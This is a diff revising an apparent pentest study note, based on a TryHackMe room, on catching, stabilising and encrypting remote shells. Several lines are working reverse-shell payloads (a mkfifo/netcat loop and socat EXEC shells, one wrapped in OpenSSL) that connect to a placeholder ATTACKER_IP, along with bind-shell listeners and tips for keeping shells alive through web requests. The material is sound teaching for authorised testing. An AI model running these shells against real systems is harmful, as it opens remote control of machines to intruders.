@@ -14,13 +14,17 @@ How to catch, stabilise, and encrypt remote shells after gaining code execution.
 
 ## Reverse vs. Bind Shells
 
+Both types provide the same shell. They differ in which side opens the connection, which determines the firewall rules that apply:
+
 | | Reverse Shell | Bind Shell |
 |--|--------------|------------|
-| **Who listens** | You (attacker) | Target |
-| **Who connects** | Target connects back to you | You connect to target |
-| **Firewall** | Works when outbound is allowed (most common) | Works when inbound is allowed |
-| **NAT** | Works behind NAT (target initiates outbound) | Blocked by NAT without port forwarding |
-| **Usage** | Default choice | Backup when outbound is blocked |
+| **Listener runs on** | Your machine | The target |
+| **Connection opened by** | The target | You |
+| **Relevant firewall rules** | Outbound rules of the target's network, often permissive | Inbound rules, usually strict |
+| **Target behind NAT** | Works | Requires port forwarding |
+| **Requirement on your side** | An address and port the target can reach | None |
+| **Exposure** | Only your listener receives the shell | Anyone who finds the open port can use it |
+| **Use** | Default choice | The target can't connect out, or you are already inside the network |
 
 ![Bind shell: the target listens, you connect to its port, and the firewall blocks the new connection from outside.](../Attachments/figures/bind-shell-blocked.svg)
 
@@ -36,14 +40,16 @@ How to catch, stabilise, and encrypt remote shells after gaining code execution.
 nc -lvnp 4444
 ```
 
-- `-l` — listen
-- `-v` — verbose (show connection info)
-- `-n` — numeric only (skip DNS)
-- `-p` — port
+| Option | Effect |
+|--------|--------|
+| `-l` | Listens for an incoming connection |
+| `-p 4444` | Local port to listen on |
+| `-v` | Prints a message when a connection arrives. Without it a new shell is easy to miss, because a raw shell shows no prompt |
+| `-n` | Skips DNS lookups, which cause delays and leave entries in the DNS log |
 
 Ports from 1024 up don't need root. Lower ones (80, 443, 53) do, but outbound firewalls are more likely to allow them.
 
-There are several netcat versions. `nc -h` tells you which one you have:
+Several netcat versions exist. `nc -h` identifies the installed one:
 
 | Version | `-e` | Bind Shell Syntax |
 |---------|------|-------------------|
@@ -79,7 +85,7 @@ mkfifo /tmp/f; nc ATTACKER_IP 4444 < /tmp/f | /bin/sh >/tmp/f 2>&1; rm /tmp/f
 mkfifo /tmp/f; nc -lvnp 8080 < /tmp/f | /bin/sh >/tmp/f 2>&1; rm /tmp/f
 ```
 
-The named pipe creates a circular data flow: netcat passes commands to the shell, shell output flows back through the pipe to netcat.
+An ordinary pipe carries data in one direction only, here from netcat to the shell. The named pipe `/tmp/f` provides the return path: the shell writes its output to it, and netcat reads from it and sends the data back.
 
 ![Your command goes through netcat and an ordinary pipe to the shell. The output goes through the named pipe back into netcat and to you.](../Attachments/figures/shell-loop-named-pipe.svg)
 
@@ -100,7 +106,7 @@ socat TCP:ATTACKER_IP:443 EXEC:"bash -li"
 socat TCP:ATTACKER_IP:443 EXEC:powershell.exe,pipes
 ```
 
-Windows needs `,pipes` for proper I/O handling.
+With `,pipes`, socat talks to the program through two ordinary pipes. By default it uses a socket pair, which native Windows programs such as PowerShell usually can't work with.
 
 ### Basic bind shell
 
@@ -122,7 +128,17 @@ socat TCP-L:5555 FILE:`tty`,raw,echo=0
 socat TCP:ATTACKER_IP:5555 EXEC:"bash -li",pty,stderr,sigint,setsid,sane
 ```
 
-Target-side options: `pty` (pseudo-terminal), `stderr` (forward errors), `sigint` (Ctrl+C handling), `setsid` (job control), `sane` (standard terminal settings).
+On the listener, `raw,echo=0` puts your terminal in raw mode, so every key is passed through unchanged. The options on the target set up the remote terminal:
+
+| Option | Effect on the target |
+|--------|----------------------|
+| `pty` | Creates a pseudo-terminal for the shell |
+| `sane` | Applies standard terminal settings |
+| `setsid` | Starts the shell in its own session, which job control requires |
+| `stderr` | Also sends error messages over the connection |
+| `sigint` | Passes a SIGINT that the socat process receives on to the shell |
+
+Ctrl+C reaches the target as an ordinary character, and the pseudo-terminal there turns it into an interrupt for the running program.
 
 ---
 
@@ -134,7 +150,7 @@ A fresh netcat shell has no terminal on the target side: `tty` answers `not a tt
 
 ![Raw shell: your own terminal handles Ctrl+C and stops netcat, so the shell is gone.](../Attachments/figures/ctrl-c-raw-shell.svg)
 
-Two separate repairs fix it. `pty.spawn` creates a terminal on the target. `stty raw -echo` makes your own terminal hand every key through untouched. After only the first one you have a prompt, but Ctrl+C still kills the connection.
+Stabilizing the shell takes two steps. `pty.spawn` creates a terminal on the target, and `stty raw -echo` makes your own terminal pass every key through unchanged. With only the first step the shell shows a prompt, but Ctrl+C still ends the connection.
 
 ![Stabilised shell: the key travels through netcat and the terminal on the target interrupts only the program that runs there.](../Attachments/figures/ctrl-c-stabilised-shell.svg)
 
@@ -167,7 +183,7 @@ stty rows 50 cols 220
 
 No Python on the target? `script -qc /bin/bash /dev/null` also gives a TTY.
 
-If your terminal breaks after the shell dies: type `reset` + Enter (blind), or `stty sane`.
+`reset` or `stty sane` turns raw mode off again after the shell has ended. Until then your terminal hides the input, so type the command anyway and press Enter.
 
 ### rlwrap (enhanced netcat)
 
@@ -175,7 +191,7 @@ If your terminal breaks after the shell dies: type `reset` + Enter (blind), or `
 rlwrap nc -lvnp 4444
 ```
 
-Adds command history (up/down arrows) and basic tab completion. Combine with the Python stabilisation steps above.
+`rlwrap` adds line editing with the arrow keys and a command history on **your** side. With `rlwrap -r`, Tab also completes words that appeared earlier in the session. It requires nothing on the target, so it also works for Windows shells, where the Python method isn't available. Ctrl+C still ends the listener.
 
 Getting files onto the target and back, with and without `curl`, is in [[File Transfers]].
 
@@ -202,7 +218,7 @@ socat OPENSSL-LISTEN:443,cert=shell.pem,verify=0 -
 socat OPENSSL:ATTACKER_IP:443,verify=0 EXEC:"bash -li"
 ```
 
-`verify=0` disables certificate verification (needed for self-signed certs).
+`verify=0` accepts any certificate. On the target it is needed because your certificate is self-signed, and on the listener because the target presents none. The traffic is encrypted either way, but neither side verifies the identity of the other.
 
 ### Encrypted + fully interactive TTY
 
@@ -272,7 +288,7 @@ Bookmark [revshells.com](https://www.revshells.com/) for quick one-liners in any
 
 ## When No Shell Arrives
 
-Don't try the next ten one-liners at random. Find out **which step** fails:
+Identify **which step** fails before you try another payload:
 
 ![First check whether the command runs at all, then whether a packet arrives at your side, then whether the connection stays open, then whether the shell answers](../Attachments/figures/shell-no-connection.svg)
 
@@ -296,7 +312,7 @@ sudo tcpdump -ni tun0 'tcp port 4444 or icmp'
 | Works for a minute, then ends | The parent was stopped, for example a web request with a time limit. Start it with `setsid` or `nohup ... &` |
 | Works by hand, not through the web page | Special characters were lost. `&`, `+` and `;` need URL encoding, or send the command as Base64 |
 
-If nothing gets out on any port, turn it round: a bind shell, a [[Web Shells|web shell]] that works inside the requests you can already make, or a tunnel over the web port, see [[Chisel]].
+If the target can't connect out on any port, use a bind shell, a [[Web Shells|web shell]] that works inside the requests you can already make, or a tunnel over the web port, see [[Chisel]].
 
 ---
 
@@ -323,4 +339,7 @@ If nothing gets out on any port, turn it round: a bind shell, a [[Web Shells|web
 ## References
 
 - [Bash manual: Redirections, /dev/tcp](https://www.gnu.org/software/bash/manual/html_node/Redirections.html)
+- [socat manual](https://man.archlinux.org/man/socat.1.en)
+- [rlwrap manual](https://github.com/hanslub42/rlwrap/blob/master/doc/rlwrap.man.in)
 - [Linux manual: ss(8)](https://man7.org/linux/man-pages/man8/ss.8.html)
+- Based on: TryHackMe, [*What the Shell?*](https://tryhackme.com/room/introtoshells)
